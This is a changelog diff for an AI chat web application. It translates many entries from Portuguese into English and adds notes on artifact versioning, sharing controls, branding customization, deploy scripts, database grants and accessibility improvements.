+  unlisted version, the current version, and an invalid, expired or revoked share all give the same 404. An artifact that
+  predates history gets its v1 in the share's own transaction (with the same 409 `<kind>_busy` and `<kind>_conflict`).
+  «Fazer minha cópia» of a versions share carries `versionNo` and creates a new artifact (v1, origin `fork`).
+- **Access choice in the share dialog** (deck, spreadsheet and document): «Só estas versões» (with the list of versions
+  to tick), «Pode ver todas as versões» and «Pode editar» (with «também pode gerenciar»), in pt, en and es. A recipient
+  of «Só estas versões» sees a selector limited to the listed versions, and exports and copies the open version.
+- Tests: isolation 9-11 and the deck export of an unlisted version (`server/isolation.shareversions.test.js`), routes
+  (`tests/routes/shares.versions.test.mjs`) and logic (`shareAccess.test.ts`, `shareLogic.test.ts`).
+- **"Todos" tab in Artifacts (`scope=all`).** `GET /api/artifacts?scope=all` lists ONE item per artifact the
+  caller can reach (own, project, chat or live-shared artifact, chosen versions or frozen copy); when several routes
+  lead to the same artifact, the highest access wins. Old copies that were already superseded and temporary chats are
+  left out. The "Todos" tab is the default, and each card shows the access (Mine, Project, Can edit, All
+  versions, Selected versions, Copy…), the current version and "Em edição agora" during an AI edit. Someone who
+  received a share of versions sees only the numbers they received, never the current version. The access sets are
+  computed once per query (`server/db/artifacts.ts`); cursor pagination applies the cut after deduplication, so no
+  artifact repeats or is skipped.
+- **`supersededBy` in `GET /api/artifacts/:kind/:id/state`.** The "Cópia antiga · abrir a atual" card now receives
+  the id of the artifact that superseded the copy, but only when the caller can read that successor; otherwise the
+  field is omitted and the id is never confirmed (`shared/artifactVersions.ts`, `server/db/artifactVersions.ts`).
+- **Owner command to link old artifact duplicates: `node scripts/migrate.mjs backfill-artifact-versions [--apply | --undo]`.**
+  Before 2.0, a chat edit of a presentation, spreadsheet or document created a new copy. The command
+  rebuilds those chains from the recorded `update_*` calls (never by title), keeps the newest row
+  as the identity, copies the content of the older ones as v1..vk (origin `backfill`) and marks the old ones with
+  `superseded_by` (linked, never merged or deleted). Every other artifact without a version gets v1 with its current content.
+  By default it is a dry run that only reports counts; `--apply` is idempotent (the second run writes 0 rows) and
+  `--undo` restores the previous state, keeping any artifact that already gained its own versions or whose version a
+  share lists. It refuses to run without the owner's rights, skips (and reports) a chain that has an active
+  edit lease, never renumbers an artifact that already has versions and writes no content or title to any log.
+  Procedure in `docs/artifact-versions-backfill.md` (pt-BR, en and es).
+  It also checks, before committing, that version numbers have no gaps, that each latest version matches its row and
+  that every touched head is idle and that the six version triggers are back on (otherwise it rolls everything back); it skips a chain whose old copy already has its own
+  versions; records the true lineage in `base_version_no`; `--undo` keeps an artifact with a later autosave and respects
+  leases; and every run reports `lockHeldMs` (if the dry run held the locks for more than 30 s, stop the app for `--apply`).
+  A stale phase («generating» or «reviewing», with no active lease) on heads the command versions or restores goes back to `idle` and is counted in `stalePhasesReset`.
+- **"Mostrar nível de confiança" preference.** In Settings → Preferences, each person decides whether the chat highlights
+  provisional values (dotted underline) and shows the confidence block that explains them. It is on by default, saved
+  to the account (table `user_preferences`, migration 0033, `GET`/`PUT /api/preferences`) and takes effect immediately, with no reload. The model
+  still generates the data; only the display is controlled, including in shared conversations, which follow the preference of
+  whoever is viewing.
+- **A new conversation appears in the sidebar as soon as the first message is sent.** The conversation is created
+  with a provisional title (the first ~40 characters of the prompt, cut at the end of a word, or the
+  attachment names when there is no text) and the `meta` event delivers it to the client before the first token. The
+  AI title renames the same entry in place; if generation fails, the provisional title (already saved) stays.
+  Temporary conversations do not change.
+- **Share with a custom expiry or no expiry.** The sharing dialog now offers
+  the preset durations (7, 30, and 90 days), a custom duration in hours or days (up to the maximum set by the
+  administrator in `sharing.maxExpiryDays`), and «Nunca». The API accepts `expiresIn: { value, unit: 'hours' | 'days' } | null`
+  (`null` = never expires) on `POST /api/shares` and `PATCH /api/shares/:token`, and still accepts `expiresInDays`.
+  «Nunca» stores `expires_at` NULL (migration 0031: the column is no longer NOT NULL and the validity functions treat
+  NULL as current); the administrator can turn it off with `sharing.allowNeverExpire` (default: on). A
+  share with no expiry is never swept by retention and appears as «Nunca expira» in the list.
+- **Product tour on first access.** The first time a person signs in, a tour of up to 7 steps
+  highlights real elements of the screen (new chat, message field, model selector, artifacts, projects,
+  share and the account menu), with a spotlight and a balloon. It works with the keyboard alone (arrows, Tab trapped in the
+  balloon, Esc exits), has "Pular tour" on every step and skips a step whose element is not on screen
+  (sidebar closed on mobile, no open chat to share). Leaving midway, skipping and finishing
+  save the state on the server per user (`not_started`, `skipped`, `completed` and the step), so another
+  browser or device does not repeat the tour. In Settings, Preferences, there are "Refazer tour"
+  (starts immediately) and "Pular tour". Text in Portuguese, English and Spanish.
+- **The tour warns when it cannot save the choice** (retries once and shows a notice). Each tab writes
+  one choice at a time, in click order, and the server keeps the last write to arrive, without depending on the
+  browser's clock: a slow "Refazer tour" does not undo a later "Pular tour", even with different
+  clocks in two browsers.
+- **`GET` and `PUT /api/tour`**: reads and writes the user's own tour state (with no row, reads
   `not_started`).
-- **Identidade visual (white-label) em runtime**: nova aba de admin em Configurações →
-  Administração → **Identidade visual** para personalizar nome do app, rótulos da sidebar,
-  título do navegador, boas-vindas (título, itálico, subtítulo), rodapé, logos (sidebar
-  claro/escuro, hero claro/escuro, ícone compacto, favicon), cor de destaque (com override
-  para o modo escuro), tema padrão (claro/escuro/sistema), formato dos botões, tipografia
-  (fontes curadas) e superfícies opcionais. Vale para todos os usuários na hora, sem novo
-  deploy. Tem prévia ao vivo (claro/escuro e no app inteiro), selo de contraste WCAG AA,
-  presets e exportar/importar JSON.
-- **Tokens derivados com contraste AA**: `shared/branding.ts` deriva `--accent`,
+- **Runtime visual identity (white-label)**: new admin tab in Settings →
+  Administration → **Branding & UI** to customize the app name, sidebar labels,
+  browser title, welcome message (title, italic, subtitle), footer, logos (sidebar
+  light/dark, hero light/dark, compact icon, favicon), accent color (with an override
+  for dark mode), default theme (light/dark/system), button shape, typography
+  (curated fonts) and optional surfaces. It applies to all users immediately, with no new
+  deploy. It has a live preview (light/dark and across the whole app), a WCAG AA contrast badge,
+  presets and JSON export/import.
+- **Derived tokens with AA contrast**: `shared/branding.ts` derives `--accent`,
   `--accent-strong`, `--on-accent`, `--accent-soft`, `--accent-text`, `--focus-ring`, `--link`,
-  raios e fontes a partir de uma cor, garantindo contraste >= 4.5:1 nos dois temas (inclusive no
-  hover). SVGs passam por sanitização (sem `<script>`, `<foreignObject>`, handlers ou URLs
-  externas) e todo logo é guardado como `data:` URL, sem hotlink.
-- **Agente de identidade visual**: a partir da URL do site da empresa (todos os fetches via
-  `safeGet`, com proteção de SSRF) ou de uma pasta/arquivos da marca (`.css`, tokens `.json`,
-  `_ds_manifest.json`, `.md`, `.zip`, `.pptx`, logos, screenshots), extrai nome, paleta,
-  tipografia, formato dos botões, tema e logos, e sintetiza o tema pelo AI Gateway (com visão
-  quando há imagens), com fallback heurístico sem LLM. Só usa como logo a marca da própria
-  empresa (link da home, header, config da página, schema.org), descarta logos de parceiros,
-  fotos de produto e banners, ignora os tokens padrão de plataformas (VTEX FastStore,
-  Bootstrap, Tailwind...), lê as cores do próprio logo e gera a versão escura/branca de um logo
-  monocromático para o outro tema.
-- **Fontes da marca sem abrir a CSP**: IBM Plex Sans/Serif (já empacotadas) são o padrão; as
-  demais fontes curadas passam por um proxy same-origin (`GET /api/branding/fonts.css` e
-  `/api/branding/fonts/...`, `server/brandingFonts.ts`) que só aceita famílias do catálogo e
-  arquivos `.woff2` do `fonts.gstatic.com`, então a CSP de egress continua só com `'self'`.
-- O texto da barra lateral fica vazio por padrão: ao lado do logo da marca aparece a palavra
-  "IA" no idioma de cada usuário (IA em português e espanhol, AI em inglês). "IA"/"AI" digitado
-  pelo admin, ou no fim do nome do app ("Natura IA"), também segue o idioma de quem vê.
-- A cor da marca também assume `--action`/`--on-action` (botões primários, enviar, toasts) e as
-  superfícies personalizadas incluem `--raised`, seguindo os tokens do redesign.
-- Rotas `GET /api/branding`, `PUT`/`DELETE /api/admin/branding`,
-  `POST /api/admin/branding/extract-url` e `POST /api/admin/branding/extract-folder`
-  (`server/routes/branding.ts`), com limites de corpo em `server/middleware/security.ts` e
-  registro em `ADMIN_MUTATION_ROUTES`.
+  radii and fonts from one color, guaranteeing contrast >= 4.5:1 in both themes (including on
+  hover). SVGs are sanitized (no `<script>`, `<foreignObject>`, handlers or external
+  URLs) and every logo is stored as a `data:` URL, with no hotlinking.
+- **Visual identity agent**: from the company's website URL (all fetches via
+  `safeGet`, with SSRF protection) or from a brand folder/files (`.css`, `.json` tokens,
+  `_ds_manifest.json`, `.md`, `.zip`, `.pptx`, logos, screenshots), it extracts name, palette,
+  typography, button shape, theme and logos, and synthesizes the theme through the AI Gateway (with vision
+  when there are images), with a heuristic fallback without an LLM. It only uses the company's own brand as the logo
+  (home link, header, page config, schema.org), discards partner logos, product
+  photos and banners, ignores the default tokens of platforms (VTEX FastStore,
+  Bootstrap, Tailwind...), reads the colors from the logo itself and generates the dark/white version of a
+  monochrome logo for the other theme.
+- **Brand fonts without opening the CSP**: IBM Plex Sans/Serif (already bundled) are the default; the
+  other curated fonts go through a same-origin proxy (`GET /api/branding/fonts.css` and
+  `/api/branding/fonts/...`, `server/brandingFonts.ts`) that only accepts families from the catalog and
+  `.woff2` files from `fonts.gstatic.com`, so the egress CSP stays `'self'` only.
+- The sidebar text is empty by default: next to the brand logo the word
+  "IA" appears in each user's language (IA in Portuguese and Spanish, AI in English). "IA"/"AI" typed
+  by the admin, or at the end of the app name ("Natura IA"), also follows the viewer's language.
+- The brand color also takes over `--action`/`--on-action` (primary buttons, send, toasts) and the
+  custom surfaces include `--raised`, following the redesign tokens.
+- Routes `GET /api/branding`, `PUT`/`DELETE /api/admin/branding`,
+  `POST /api/admin/branding/extract-url` and `POST /api/admin/branding/extract-folder`
+  (`server/routes/branding.ts`), with body limits in `server/middleware/security.ts` and
+  registration in `ADMIN_MUTATION_ROUTES`.
 
 ### Changed
 
@@ -1483,736 +1505,741 @@ into this file, as one dated version section, at release time by
   mudou: `locales/catalogs.test.js` compara cada chave com snapshots dos catálogos anteriores e
   exige as mesmas chaves em pt/en/es. Como adicionar chaves e domínios:
   `client/src/lib/locales/README.md`.
-- O menu "+" do compositor limita a própria altura ao espaço acima do botão e rola, para que um item a mais não
-  passe por baixo da barra superior em telas com o compositor no alto.
-- **O guia de gráficos diz que uma distribuição já agrupada em faixas é desenhada como histograma.** Antes o modelo
-  desenhava as faixas de um candidato de distribuição como barras (0 de 3 no caso da avaliação).
-- **Migração `0010_admin_usage_read`**: uma política SELECT em `usage_ledger` (`aipa_admin_read`, presa à
-  flag de admin e a uma identidade) e o índice `(kind, created_at)`. O índice bloqueia os inserts do
-  razão enquanto é construído (segundos no volume atual); rollback com `down --to 0009`. Só
-  `server/db/adminUsage.js` lê o razão com a flag, e devolve agregados; o isolamento por usuário das demais
-  tabelas e das escritas do razão não muda.
-- **`scripts/bench/explain.sql`** ganha `-v count_functions=1` (chamadas de `aip_project_rank` e de
-  `aip_my_project_ids` por consulta, via `pg_stat_xact_user_functions`; precisa de
-  `track_functions = 'all'`) e `-v membership=rank` (o teste por linha de antes da 0008, para comparar
-  com um banco sem ela).
-- **SQL do app** (`server/ownerScopedWrites.js`, `server/db/projects.js`): os filtros de pertinência
-  usam o conjunto; leituras de papel continuam com `aip_project_rank()`.
-- **A lista de compartilhamentos saiu de Configurações > Ferramentas.** A chave de compartilhamento ao vivo continua lá.
-- **`client/dist` e `server-dist` só em PRs de release**: os nomes com hash faziam dois PRs de client
-  em paralelo conflitarem sempre. PRs de feature não commitam mais esses artefatos; a CI confere se
-  estão em dia só quando o branch é `release/*` ou o PR tem a label `release`
-  (`tests/ci/dist-drift-mode.sh`). Nos demais PRs o build continua obrigatório. Antes de qualquer
-  deploy, rode `npm run bundle`.
-- **AppKit vira o boot padrão**: `node server-dist/index.cjs` agora é um launcher fino
-  (`server/boot.cjs`) que sobe o app pelo Databricks AppKit (`server-dist/appkit.mjs`): `/health`
-  responde `{"status":"ok"}` em JSON, e todas as rotas do Express continuam iguais, montadas dentro do
-  `server()` do AppKit. `npm run build:server` (e `npm run bundle`) gera os três arquivos
-  (`index.cjs`, `legacy.cjs` e o lado AppKit dividido em `appkit.mjs` + chunks `appkit-*.mjs`, porque o
-  Databricks Apps recusa o deploy se qualquer arquivo passar de 10 MB); o script `build:server:appkit`
-  deixa de existir.
-- **Sem plugin `lakebase()` no AppKit**: o `server/db.js` continua dono do pool do Postgres, então o
-  boot não pede `PGPORT`/`PGSSLMODE`/`LAKEBASE_ENDPOINT`. A telemetria interna do AppKit segue
-  desligada (`disableInternalTelemetry: true`). Decisões no
-  [ADR 0001](docs/adr/0001-appkit.md), agora em inglês e com status Accepted.
-- **CI com G-boot**: depois do `npm run bundle`, o passo "Boot (G-boot)" roda
-  `tests/appkit-boot.test.mjs` contra o `server-dist/` gerado e um workspace simulado (SCIM `/Me`):
-  AppKit por padrão, legado com `APPKIT_BOOT=0`, body JSON de 2 MB sem 413, **todo arquivo de
-  `server-dist/` ≤ 9,5 MB** (folga sob o limite de 10 MB por arquivo) e `app.yaml` sem `APPKIT_BOOT: '1'`.
-- `docs/custos-e-posicionamento.md` virou `docs/costs-and-positioning.md`; o caminho antigo
-  mantém um aviso de mudança por uma release.
-- **FAQ de segurança**: a resposta sobre isolamento entre usuários dizia que não havia teste
-  automatizado de dois usuários; a suíte de isolamento e os testes de rota com dois usuários
-  já rodam na CI. RLS continua pendente.
-- **Onboarding e README**: o pré-requisito dizia Node.js 18+; o mínimo é Node.js 22.18
-  (`engines` do `package.json`). A guarda compara também a versão menor quando o texto a cita.
-- **SECURITY.md**: o cache do vínculo e-mail ↔ token guarda um resultado definitivo por 5 min e
-  um não verificado (timeout, 5xx) por 30 s; o texto dizia só 5 min.
-- **TypeScript de verdade para `.ts`**: o `tsconfig.json` liga `strict`, `noUncheckedIndexedAccess`,
-  `verbatimModuleSyntax`, `erasableSyntaxOnly` e `allowImportingTsExtensions` para arquivos `.ts`; o
-  JavaScript segue sem checagem (`checkJs: false`). O job `typecheck` da CI deixa de passar sem checar nada.
-- **`shared/**` em TypeScript**: `deckTheme`, `markdownSafety`, `pythonUdf` e `sheetModel` viram `.ts`
-  com tipos explícitos (tema do deck, modelo da planilha, contexto de fórmula). Cada `.js` virou um shim
-  de uma linha (`export * from './x.ts'`), então nenhum importador mudou. O bundle do servidor e o build
-  do client têm o mesmo comportamento de antes. Regra e motivos no
-  [ADR 0006](docs/adr/0006-typescript.md); convenções no `CONTRIBUTING.md` (seção TypeScript).
-- **Os scripts de deploy compilam antes de deployar**: `deploy.sh` e `deploy.ps1` rodam
-  `npm run bundle` antes do `bundle deploy` e param se o build falhar, já que os PRs de feature
-  não commitam mais `client/dist`/`server-dist`. Pular: `--skip-build` / `-SkipBuild` /
-  `AI_PRISM_SKIP_BUILD=1`. Sem `npm` no PATH, o script para no início e indica as duas opções.
-- As mensagens de `deploy.sh`/`deploy.ps1` agora saem em inglês (os nomes de parâmetro não mudaram).
-- `dashboards/README.md` em inglês, com traduções em `docs/pt-BR/dashboards/` e `docs/es/dashboards/`.
-- **Motor de turno único** (`server/turn.js`): `/api/chat`, `/continue` e `/regenerate` passam a
-  montar a conversa (`prepareTurn`) e a finalizar o turno (`finishTurn`: deck, blocos, avisos,
-  persistência, eventos `blocks`/`usage`) pelo mesmo código, em vez de três cópias. A sequência de
-  eventos SSE de cada rota não muda; um teste de paridade das três rotas protege isso.
-- **Cliente que desconecta no meio do turno**: o servidor fecha o stream. Durante o laço de tools,
-  não abre nenhuma nova rodada de modelo, a resposta interrompida não é gravada (nem
-  título/embeddings) e a mensagem do usuário fica para o "Gerar resposta" (`/continue`). Uma
-  desconexão durante a geração dos slides de um deck ainda não interrompe os workers: o deck termina
-  e é gravado, como antes.
-- As mensagens do servidor (inclusive as do launcher `server/boot.cjs` e as de migração/grants) saem
-  como uma linha JSON em vez de texto livre; o início de cada mensagem não mudou, então as buscas de
-  `docs/operations.md` §2 continuam valendo. A linha do pool por usuário não traz mais o e-mail: traz o
+- The composer's "+" menu limits its own height to the space above the button and scrolls, so that an extra item
+  does not slide under the top bar on screens with the composer at the top.
+- **The chart guide says that a distribution already grouped into bins is drawn as a histogram.** Before, the model
+  drew the bins of a distribution candidate as bars (0 of 3 in the evaluation case).
+- **Migration `0010_admin_usage_read`**: a SELECT policy on `usage_ledger` (`aipa_admin_read`, tied to the admin flag and
+  an identity) and the `(kind, created_at)` index. The index blocks ledger inserts while it is built (seconds at the
+  current volume); rollback with `down --to 0009`. Only `server/db/adminUsage.js` reads the ledger with the flag, and it
+  returns aggregates; per-user isolation of the other tables and of ledger writes does not change.
+- **`scripts/bench/explain.sql`** gains `-v count_functions=1` (calls of `aip_project_rank` and `aip_my_project_ids` per
+  query, via `pg_stat_xact_user_functions`; needs `track_functions = 'all'`) and `-v membership=rank` (the per-row test
+  from before 0008, to compare with a database without it).
+- **App SQL** (`server/ownerScopedWrites.js`, `server/db/projects.js`): the membership filters use the set; role reads
+  stay with `aip_project_rank()`.
+- **The share list left Settings > Tools.** The live-sharing switch stays there.
+- **`client/dist` and `server-dist` only in release PRs**: the hashed names made two parallel client
+  PRs always conflict. Feature PRs no longer commit these artifacts; CI checks that
+  they are up to date only when the branch is `release/*` or the PR has the `release` label
+  (`tests/ci/dist-drift-mode.sh`). On the other PRs the build is still required. Before any
+  deploy, run `npm run bundle`.
+- **AppKit becomes the default boot**: `node server-dist/index.cjs` is now a thin launcher
+  (`server/boot.cjs`) that starts the app through Databricks AppKit (`server-dist/appkit.mjs`): `/health`
+  responds `{"status":"ok"}` as JSON, and all Express routes stay the same, mounted inside AppKit's
+  `server()`. `npm run build:server` (and `npm run bundle`) generates the three files
+  (`index.cjs`, `legacy.cjs`, and the AppKit side split into `appkit.mjs` + `appkit-*.mjs` chunks, because
+  Databricks Apps refuses the deploy if any file exceeds 10 MB); the `build:server:appkit` script no longer
+  exists.
+- **No `lakebase()` plugin in AppKit**: `server/db.js` still owns the Postgres pool, so the boot does not ask
+  for `PGPORT`/`PGSSLMODE`/`LAKEBASE_ENDPOINT`. AppKit's internal telemetry stays off
+  (`disableInternalTelemetry: true`). Decisions in
+  [ADR 0001](docs/adr/0001-appkit.md), now in English and with status Accepted.
+- **CI with G-boot**: after `npm run bundle`, the "Boot (G-boot)" step runs
+  `tests/appkit-boot.test.mjs` against the generated `server-dist/` and a simulated workspace (SCIM `/Me`):
+  AppKit by default, legacy with `APPKIT_BOOT=0`, a 2 MB JSON body without 413, **every file in
+  `server-dist/` ≤ 9.5 MB** (headroom under the 10 MB per-file limit) and `app.yaml` without `APPKIT_BOOT: '1'`.
+- `docs/custos-e-posicionamento.md` became `docs/costs-and-positioning.md`; the old path
+  keeps a moved notice for one release.
+- **Security FAQ**: the answer about isolation between users said there was no automated
+  two-user test; the isolation suite and the two-user route tests
+  already run in CI. RLS is still pending.
+- **Onboarding and README**: the prerequisite said Node.js 18+; the minimum is Node.js 22.18
+  (`engines` of `package.json`). The guard also compares the minor version when the text cites it.
+- **SECURITY.md**: the email ↔ token binding cache keeps a definitive result for 5 min and
+  an unverified one (timeout, 5xx) for 30 s; the text said only 5 min.
+- **Real TypeScript for `.ts`**: `tsconfig.json` turns on `strict`, `noUncheckedIndexedAccess`,
+  `verbatimModuleSyntax`, `erasableSyntaxOnly` and `allowImportingTsExtensions` for `.ts` files; JavaScript is
+  still unchecked (`checkJs: false`). The CI `typecheck` job no longer passes without checking anything.
+- **`shared/**` in TypeScript**: `deckTheme`, `markdownSafety`, `pythonUdf` and `sheetModel` become `.ts`
+  with explicit types (deck theme, spreadsheet model, formula context). Each `.js` became a one-line shim
+  (`export * from './x.ts'`), so no importer changed. The server bundle and the client build
+  behave the same as before. Rule and reasons in
+  [ADR 0006](docs/adr/0006-typescript.md); conventions in `CONTRIBUTING.md` (TypeScript section).
+- **The deploy scripts build before deploying**: `deploy.sh` and `deploy.ps1` run
+  `npm run bundle` before `bundle deploy` and stop if the build fails, since feature PRs
+  no longer commit `client/dist`/`server-dist`. To skip: `--skip-build` / `-SkipBuild` /
+  `AI_PRISM_SKIP_BUILD=1`. Without `npm` on the PATH, the script stops at the start and points to the two options.
+- The `deploy.sh`/`deploy.ps1` messages now come out in English (the parameter names did not change).
+- `dashboards/README.md` in English, with translations in `docs/pt-BR/dashboards/` and `docs/es/dashboards/`.
+- **Single turn engine** (`server/turn.js`): `/api/chat`, `/continue` and `/regenerate` now build the
+  conversation (`prepareTurn`) and finalize the turn (`finishTurn`: deck, blocks, notices,
+  persistence, `blocks`/`usage` events) through the same code, instead of three copies. Each route's
+  SSE event sequence does not change; a parity test of the three routes protects this.
+- **Client that disconnects mid-turn**: the server closes the stream. During the tools loop, it does
+  not open any new model round, the interrupted answer is not saved (nor the title/embeddings) and
+  the user's message is left for "Gerar resposta" (`/continue`). A disconnect during a deck's slide
+  generation still does not interrupt the workers: the deck finishes and is saved, as before.
+- Server messages (including those from the `server/boot.cjs` launcher and the migration/grants ones) are
+  emitted as a JSON line instead of free text; the start of each message did not change, so the searches in
+  `docs/operations.md` §2 remain valid. The per-user pool line no longer carries the email: it carries the
   `user_hash`.
-- Os testes e2e rodam o SPA com os mesmos cabeçalhos de segurança da produção
-  (`client/e2e/fixture-server.mjs`); `client/e2e/csp-report-only.spec.mjs` prova que o preview do
-  deck, o editor HTML e o preview do design system continuam funcionando sob a CSP report-only.
-- `docs/security-threat-model.md` (G4–G6, C11, C17, C18 e as pendências G-live em §7.1) e
-  `docs/security-faq.md` (respostas 12, 15 e 16, em inglês, português e espanhol).
-- **Um `permission denied` (42501) no SP não troca mais para a identidade do usuário**: o app avisa
-  no log, pede uma rodada de grants (no máximo a cada 5 minutos, sem esperar por ela) e devolve o
-  erro original. Os outros motivos de fallback (login recusado, role inexistente, conexão) não
-  mudaram.
-- **`deploy.sh` e `deploy.ps1`**: o job de auto-config agora roda antes do `apps deploy`; logo antes
-  de publicar o código o script abre o hand-off de dono para o SP (`node scripts/migrate.mjs
-  prepare`) e, a partir daí, toda saída roda `node scripts/migrate.mjs up --role <SP>` como quem faz o
-  deploy (dono do banco), que aplica os grants ou, com a 0002 ainda adiada, só fecha o hand-off. O
-  deploy só termina com sucesso com o hand-off fechado. A credencial do banco é gerada pela CLI e
-  nunca é impressa. Sem `node` no PATH o hand-off nunca é aberto e o deploy falha no fim.
-  A limpeza fica armada desde antes do `prepare` (também em falha ou interrupção depois do commit dele):
-  antes de publicar o código ela só revoga (`node scripts/migrate.mjs close --role <SP>`), depois roda o
+- The e2e tests run the SPA with the same security headers as production
+  (`client/e2e/fixture-server.mjs`); `client/e2e/csp-report-only.spec.mjs` proves that the deck
+  preview, the HTML editor and the design system preview keep working under the report-only CSP.
+- `docs/security-threat-model.md` (G4–G6, C11, C17, C18 and the G-live pending items in §7.1) and
+  `docs/security-faq.md` (answers 12, 15 and 16, in English, Portuguese and Spanish).
+- **A `permission denied` (42501) on the SP no longer falls back to the user's identity**: the app warns
+  in the log, requests a round of grants (at most every 5 minutes, without waiting for it) and returns the
+  original error. The other fallback reasons (login refused, missing role, connection) did not
+  change.
+- **`deploy.sh` and `deploy.ps1`**: the auto-config job now runs before `apps deploy`; right before
+  publishing the code the script opens the owner hand-off for the SP (`node scripts/migrate.mjs
+  prepare`) and, from then on, every exit runs `node scripts/migrate.mjs up --role <SP>` as the person
+  running the deploy (database owner), which applies the grants or, with 0002 still deferred, just closes the hand-off. The
+  deploy only finishes successfully with the hand-off closed. The database credential is generated by the CLI and
+  is never printed. Without `node` on the PATH the hand-off is never opened and the deploy fails at the end.
+  Cleanup is armed from before `prepare` (also on failure or interruption after its commit):
+  before the code is published it only revokes (`node scripts/migrate.mjs close --role <SP>`), afterwards it runs
   `up --role`.
-- **Job de auto-config**: passa as tabelas do app de quem faz o deploy ao `ai_prism_owner` (sem abrir
-  o hand-off do SP), cria `app_admins` como `ai_prism_owner` e não concede mais `CREATE` no `public`
-  nem no banco ao SP.
-- **`App.jsx` dividido** (1.211 → 80 linhas): o estado vive em `client/src/app/hooks/`
-  (`useSettingsState`, `useSessions`, `useTurnStream`, `useStudios`, `useDeckFocus`) e o layout em
-  `client/src/app/{Shell,Header,ChatView,Toasts}.jsx`. `makeSSEHandler` agora mora em
-  `useTurnStream.js`, com testes unitários.
-- **Cabeçalho cabe em 390 px**: em telas de toque (ponteiro grosso) todos os controles do cabeçalho
-  (menu, modelo, Tools, taxímetro, Configurações) são alvos de 44 × 44 px; com mouse, Tools e
-  taxímetro ficam em 36 px; o ícone de Tools fica visível; o taxímetro vira só o ícone no celular; o seletor de
-  modelo trunca o nome. Todos os botões do cabeçalho têm nome acessível (axe `button-name` = 0 no
-  cabeçalho; no total das 16 telas medidas, 24 → 16).
-- **Seletor de modelo**: sem texto fixo em português ("Modelos via AI Gateway", "visão" agora vêm do
-  catálogo de UI), três modelos **Recomendados** no topo, **Mais modelos** agrupado por provedor e com
-  busca (sem acento, sem caixa), e o selo de imagem só aparece na minoria ("Só texto" quando a maioria
-  aceita imagens).
-- **Popovers do cabeçalho** (modelo, tools, taxímetro): `role="dialog"`, `aria-expanded`, **Esc**
-  fecha e devolve o foco ao botão; setas navegam na lista de modelos. O do taxímetro também fecha ao
-  trocar de conversa ou de rota.
-- **Toasts**: `role="status"` (ou `alert` para erros), ícone de erro na cor `--danger` (não mais na
-  cor da marca), o tempo para sumir pausa com o mouse ou o foco em cima, e a pilha fica acima dos
-  estúdios (`z-toast`).
-- **Selo de contagem das Tools** neutro (era vermelho e parecia "2 alertas").
-- Comentário do `Header.jsx` documenta os alvos de toque de 44 px (todo controle do cabeçalho em tela de toque; Tools e taxímetro ficam em 36 px com mouse).
-- **Compositor acessível**: a caixa segue o padrão combobox do ARIA 1.1 (um contêiner
-  `role=combobox` dono da lista; o `textarea` dentro dele mantém o papel nativo de campo de várias
-  linhas, sem `role` próprio, então o axe fica limpo), com autocomplete em lista (sugestões do `/`
-  em `role=listbox`/`option`, opção ativa via `aria-activedescendant`, contagem anunciada numa
-  região `polite`); o menu `+` é um botão de menu (`role=menu`/`menuitem`); setas navegam, Esc fecha
-  sem perder o texto; foco visível pelo token
-  `--focus-ring` na borda do compositor; botões de remover anexo com nome ("Remover relatorio.csv").
-- **Alvos maiores**: enviar, parar, `+`, microfone e modo de voz com 44 px no celular e 36 px a
-  partir de `md`; a caixa de texto passa de 20 para 32 px de altura no desktop.
-- **Enviar desabilitado usa o token de desabilitado** (`--disabled-bg`/`--disabled-text`) em vez do
-  acento a 40 % de opacidade; o botão ativo usa `--accent-strong`.
-- **Colar anexa qualquer arquivo da área de transferência**, não só imagens; arrastar e soltar
-  mantém o destaque estável e mostra uma dica.
-- **Ditado no idioma da interface** (era sempre pt-BR).
-- **Cores do gráfico vêm dos tokens** (ou de `--chart-1…5` / `--chart-neutral` do design system):
-  numa comparação de duas séries o período anterior fica neutro e o atual na cor primária, nunca o
-  vermelho da marca no período anterior; o PNG exportado usa as mesmas cores.
-- **Cards de artefato com uma anatomia só** (ícone, título, meta, ação principal, secundária) e
-  layout por container query: na coluna estreita ao lado de um estúdio as ações descem para baixo do
-  título em vez de espremê-lo. O teaser do documento vem do primeiro parágrafo, sem sintaxe de tabela.
-- **Raciocínio num `<details>` nativo**; a região da resposta é `aria-live="polite"` com
-  `aria-busy` enquanto o texto chega.
-- **Ações das mensagens**: botões de ícone com `aria-label`, ≥ 32 px com mouse e ≥ 44 px em toque;
-  nas mensagens do usuário as ações aparecem com um toque no celular; a barra de ações some em
-  linhas vazias ou com erro, inclusive numa resposta parcial que termina com aviso de erro (ali o
-  **Tentar de novo** é a única ação; modelo, tokens e custo continuam visíveis).
-- **Idioma de fallback da interface é o inglês**: navegadores em idiomas que a UI não traz
-  (francês, alemão, japonês…) recebem a interface em inglês, não em português. pt/en/es continuam
-  detectados como antes (`client/src/lib/i18n.jsx`).
-- **Barra lateral na ordem esperada**: Nova conversa, Buscar conversas, conversas, e conta +
-  Configurações por último, no canto inferior esquerdo. Trilho recolhido com alvos de 44 px,
-  nomes acessíveis e tooltips; ações de linha (renomear, excluir) acessíveis por teclado e por
-  toque, não só por hover.
-- **Gaveta no celular é um diálogo modal**: o foco entra e fica preso, Esc e a área escurecida
-  fecham, e o foco volta ao botão de menu; fechada, sai da ordem de Tab.
-- **Histórico acessível**: landmark `<main>`, busca, ordenação e caixas de seleção com nome
-  (Lighthouse a11y era 62), alvos de 32/44 px, exclusão em massa na cor de perigo, estados vazios e
-  sem resultado terminam numa ação.
-- **Skeletons com o formato das linhas** que substituem, anunciados uma vez para leitores de tela.
-- **Troca de tema com transição de 200 ms**; instantânea com `prefers-reduced-motion`.
-- **Backfill do ledger de custos virou migração de dados do dono**: a cópia única do histórico
-  anterior ao ledger lia as mensagens de todos os usuários a cada processo; agora é
-  `node scripts/migrate.mjs backfill-usage`, rodado uma vez pelo dono do banco (desliga e religa o
-  `FORCE` na própria transação; idempotente). A função não usada `getUsageStats` (leitura entre
-  usuários) saiu.
-- **Correção de preços semeados só numa requisição de admin**: `model_catalog_overrides` é tabela
-  de admin; a correção roda na primeira requisição de um admin e só é marcada como feita depois de
-  rodar.
-- **Testes**: `server/isolation.test.js` roda `db.js` como o papel não-dono `ai_prism_app`
-  (`scripts/ci/pg-roles.sql`) e passa de 10 para 19 casos (8 tabelas que faltavam e um `SELECT`
-  cru por tabela); novo `server/rls.test.js` (16 casos). A CI cria o papel e exige
+- **Auto-config job**: moves the app's tables from the person running the deploy to `ai_prism_owner` (without opening
+  the SP hand-off), creates `app_admins` as `ai_prism_owner` and no longer grants `CREATE` on `public`
+  or on the database to the SP.
